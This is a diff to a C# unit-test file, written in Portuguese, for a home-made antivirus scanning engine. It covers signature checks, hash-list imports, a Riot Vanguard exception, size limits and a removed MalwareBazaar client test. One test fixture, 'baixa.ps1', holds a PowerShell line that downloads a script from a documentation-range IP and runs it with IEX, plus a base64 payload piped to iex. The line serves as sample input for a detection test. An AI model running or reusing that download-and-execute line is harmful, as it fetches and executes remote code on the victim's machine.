@@ -394,7 +394,7 @@ public sealed class MotorProprioTests : IDisposable
         var fonte = Arquivo("Programas.cs", Encoding.UTF8.GetBytes(texto));
         var doc = Arquivo("V-antivirus-proprio.md", Encoding.UTF8.GetBytes("Exemplo: IEX (New-Object Net.WebClient).DownloadString(...) e [Convert]::FromBase64String\r\n"));
         var script = Arquivo("baixa.ps1", Encoding.UTF8.GetBytes("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a'); [Convert]::FromBase64String($x) | iex\r\n"));
-        var motor = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.Falha), null, new OpcoesMotorProprio { Paralelismo = 1 });
+        var motor = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.Falha), new OpcoesMotorProprio { Paralelismo = 1 });
         var r = (await motor.VarrerAsync([fonte, doc, script], null, CancellationToken.None)).Itens.ToDictionary(i => Path.GetFileName(i.Caminho));
         Assert.Equal(EstadoItem.SemDeteccaoLocal, r["Programas.cs"].Estado);
         Assert.Equal(EstadoItem.SemDeteccaoLocal, r["V-antivirus-proprio.md"].Estado);
@@ -405,7 +405,7 @@ public sealed class MotorProprioTests : IDisposable
     public void Falha_na_assinatura_nao_vira_arquivo_nao_lido()
     {
         var dll = Arquivo("SketchUpAPI.dll", CriarPe(".data", false, false, 0x1000, "GetTickCount", "Sleep"));
-        var motor = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.Falha), null);
+        var motor = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.Falha));
         Assert.Equal(EstadoItem.SemDeteccaoLocal, motor.Analisar(dll, CancellationToken.None).Estado);
     }
 
@@ -419,7 +419,7 @@ public sealed class MotorProprioTests : IDisposable
         using var bases = new ColecaoBasesHashes(Path.Combine(_dir, "bases"));
         var hashListado = Hash256.De(SHA256.HashData(File.ReadAllBytes(listado)));
         bases.Importar(ColecaoBasesHashes.FonteUsuario, new ListaHashesLida([hashListado], 1, 0, 0), DateTimeOffset.UtcNow, DateTimeOffset.UtcNow, false);
-        var motor = new MotorProprio(PacoteRegras.Embutido(), bases, null, null, new OpcoesMotorProprio { Paralelismo = 2 });
+        var motor = new MotorProprio(PacoteRegras.Embutido(), bases, null, new OpcoesMotorProprio { Paralelismo = 2 });
         var r = await motor.VarrerAsync([benigno, listado, suspeito, tranquilo], null, CancellationToken.None);
         Assert.False(r.Cancelado);
         var porNome = r.Itens.ToDictionary(i => Path.GetFileName(i.Caminho));
@@ -433,13 +433,13 @@ public sealed class MotorProprioTests : IDisposable
         // Hash listado + assinatura válida de outra empresa = suspeito (certificado roubado ou erro da lista), nunca "vírus conhecido"
         var hashPe = Hash256.De(SHA256.HashData(File.ReadAllBytes(tranquilo)));
         bases.Importar(ColecaoBasesHashes.FonteUsuario, new ListaHashesLida([hashPe], 1, 0, 0), DateTimeOffset.UtcNow, DateTimeOffset.UtcNow, false);
-        var comAssinatura = new MotorProprio(PacoteRegras.Embutido(), bases, new AssinaturaFixa(EstadoAssinatura.Valida), null);
+        var comAssinatura = new MotorProprio(PacoteRegras.Embutido(), bases, new AssinaturaFixa(EstadoAssinatura.Valida));
         var c = comAssinatura.Analisar(tranquilo, CancellationToken.None);
         Assert.Equal(EstadoItem.Suspeito, c.Estado);
         Assert.Contains("assinatura válida de Fornecedor Teste", c.Motivo, StringComparison.Ordinal);
 
         // Arquivo da Microsoft na lista (ex.: cmstp.exe no ThreatFox) = limpo
-        var ms = new MotorProprio(PacoteRegras.Embutido(), bases, new AssinaturaMicrosoft(), null).Analisar(tranquilo, CancellationToken.None);
+        var ms = new MotorProprio(PacoteRegras.Embutido(), bases, new AssinaturaMicrosoft()).Analisar(tranquilo, CancellationToken.None);
         Assert.Equal(EstadoItem.SemDeteccaoLocal, ms.Estado);
         Assert.True(CataCarnica.Core.Simples.VerificacaoCompleta.Ignorar(@"C:\Windows\WinSxS\amd64_x\cmstp.exe", null));
         Assert.True(CataCarnica.Core.Simples.VerificacaoCompleta.Ignorar(@"C:\Windows\System32\config\SAM", null));
@@ -451,12 +451,12 @@ public sealed class MotorProprioTests : IDisposable
         File.Copy(tranquilo, vgcListado, true);
         var vgcSuspeito = Path.Combine(pastaVanguard, "vgk.sys");
         File.Copy(suspeito, vgcSuspeito, true);
-        var riot = new MotorProprio(PacoteRegras.Embutido(), bases, new AssinaturaRiot(), null);
+        var riot = new MotorProprio(PacoteRegras.Embutido(), bases, new AssinaturaRiot());
         Assert.Equal(EstadoItem.SemDeteccaoLocal, riot.Analisar(vgcListado, CancellationToken.None).Estado);
         Assert.Contains("Antitrapaça (Riot Vanguard)", riot.Analisar(vgcSuspeito, CancellationToken.None).Motivo, StringComparison.Ordinal);
 
         // Catálogo do Windows dispensa a heurística
-        var cat = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.CatalogoWindows), null).Analisar(suspeito, CancellationToken.None);
+        var cat = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.CatalogoWindows)).Analisar(suspeito, CancellationToken.None);
         Assert.Equal(EstadoItem.SemDeteccaoLocal, cat.Estado);
 
         var resumo = ResumoVarredura.Calcular(MotorProprio.NomeMotor, MotorProprio.Versao, null, EstadoBase.Atualizada, 4, [], r);
@@ -468,10 +468,10 @@ public sealed class MotorProprioTests : IDisposable
     public void Motor_respeita_limite_de_tamanho_e_arquivo_ausente()
     {
         var grande = Arquivo("grande.bin", new byte[4096]);
-        var motor = new MotorProprio(PacoteRegras.Embutido(), null, null, null, new OpcoesMotorProprio { LimiteHash = 1024, LimiteConteudo = 512 });
+        var motor = new MotorProprio(PacoteRegras.Embutido(), null, null, new OpcoesMotorProprio { LimiteHash = 1024, LimiteConteudo = 512 });
         Assert.Equal(EstadoItem.Ignorado, motor.Analisar(grande, CancellationToken.None).Estado);
         Assert.Equal(EstadoItem.Falha, motor.Analisar(Path.Combine(_dir, "nao-existe.bin"), CancellationToken.None).Estado);
-        var medio = new MotorProprio(PacoteRegras.Embutido(), null, null, null, new OpcoesMotorProprio { LimiteHash = 8192, LimiteConteudo = 512 }).Analisar(grande, CancellationToken.None);
+        var medio = new MotorProprio(PacoteRegras.Embutido(), null, null, new OpcoesMotorProprio { LimiteHash = 8192, LimiteConteudo = 512 }).Analisar(grande, CancellationToken.None);
         Assert.Contains(medio.PorMotor!, a => a.Motor == "Conteúdo" && a.Veredito == VereditoMotor.Ignorado);
     }
 
@@ -564,32 +564,4 @@ public sealed class MotorProprioTests : IDisposable
         }
     }
 
-    [Fact]
-    public async Task Cliente_malwarebazaar_trata_respostas_e_intervalo()
-    {
-        var h = Convert.ToHexStringLower(SHA256.HashData("z"u8));
-        var agora = DateTimeOffset.UtcNow;
-        using var ok = new HandlerFixo(HttpStatusCode.OK, $"\"first_seen_utc\",\"sha256_hash\"\n\"2026-11-26\",\"{h}\"\n");
-        using (var c = new ClienteMalwareBazaar(ok))
-        {
-            var r = await c.BaixarRecentesAsync("CHAVE-SECRETA", null, agora, CancellationToken.None);
-            Assert.True(r.Sucesso, r.Mensagem);
-            Assert.Equal(1, r.Lista!.LinhasValidas);
-            Assert.Contains("/CHAVE-SECRETA/recent.csv", ok.Pedido!.AbsolutePath, StringComparison.Ordinal);
-            var cedo = await c.BaixarRecentesAsync("CHAVE-SECRETA", agora.AddHours(-1), agora, CancellationToken.None);
-            Assert.False(cedo.Sucesso);
-        }
-
-        using var negado = new HandlerFixo(HttpStatusCode.Unauthorized, "no");
-        using var limite = new HandlerFixo(HttpStatusCode.TooManyRequests, "no");
-        using var html = new HandlerFixo(HttpStatusCode.OK, "<html>login</html>");
-        foreach (var (hd, trecho) in new[] { (negado, "401"), (limite, "429"), (html, "Nenhum SHA-256") })
-        {
-            using var c = new ClienteMalwareBazaar(hd);
-            var r = await c.BaixarRecentesAsync("CHAVE-SECRETA", null, agora, CancellationToken.None);
-            Assert.False(r.Sucesso);
-            Assert.Contains(trecho, r.Mensagem, StringComparison.Ordinal);
-            Assert.DoesNotContain("CHAVE-SECRETA", r.Mensagem, StringComparison.Ordinal);
-        }
-    }
 }
